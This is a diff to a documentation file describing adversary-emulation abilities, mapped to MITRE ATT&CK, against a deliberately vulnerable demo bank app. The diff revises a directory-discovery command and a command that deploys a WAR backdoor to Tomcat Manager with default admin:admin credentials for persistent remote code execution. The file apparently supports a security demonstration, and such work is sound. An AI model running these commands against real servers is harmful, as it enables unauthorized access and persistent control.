@@ -43,8 +43,8 @@ All abilities are named with the `BB-` prefix. Each is a custom ability created 
 
 ### BB-FSLayout
 **MITRE:** T1083 — File and Directory Discovery
-**Command:** `ls -la /app /opt /home /var/www 2>/dev/null`
-**What it does:** Maps the top-level directory structure. Confirms `/app` is the Flask application root, `/opt/tomcat` is the Tomcat installation, and `/app/react-app` is the Next.js build. Reveals the data directory containing the Mars Banking Initiative git repository.
+**Command:** `ls -la /home /opt /tmp /var/log /root 2>/dev/null`
+**What it does:** Maps key directories on the Broken Bank Ubuntu host — home directories, installed software in /opt, temp files, logs, and root's home. Note: `/app` and `/var/www` only exist inside the Docker container; this ability runs on the host OS.
 
 ---
 
@@ -225,8 +225,9 @@ No exploit required — just asking in the right way. The audience sees the AI h
 
 ### BB-WARDeploy
 **MITRE:** T1505.003 — Server Software Component: Web Shell
-**Command:** `curl -s -u admin:admin "http://localhost:9999/manager/text/deploy?path=/backdoor" -T $(find /app -name exploit-app.war 2>/dev/null | head -1)`
-**What it does:** Deploys the included `exploit-app.war` backdoor to Tomcat Manager using the default `admin:admin` credentials (confirmed in BB-CredLeak / BB-TomcatProbe). The WAR contains all six exploit servlets. Once deployed at `/backdoor`, it provides a persistent RCE path that survives application restarts and is independent of any vulnerability being patched in the main app.
+**Command:** `docker cp gocortex-broken-bank:/app/exploit-app/target/exploit-app.war /tmp/exploit-app.war 2>/dev/null && curl -s -u admin:admin "http://localhost:9999/manager/text/deploy?path=/backdoor" -T /tmp/exploit-app.war`
+**What it does:** Copies the `exploit-app.war` backdoor out of the Docker container to the host, then deploys it to Tomcat Manager using default `admin:admin` credentials. The WAR contains all six exploit servlets. Once deployed at `/backdoor`, it provides a persistent RCE path that survives application restarts.
+> **Fix note:** Original command used `find /app` which only works inside the container. Since Hermes runs on the host, `docker cp` is used to extract the WAR first.
 
 ---
 
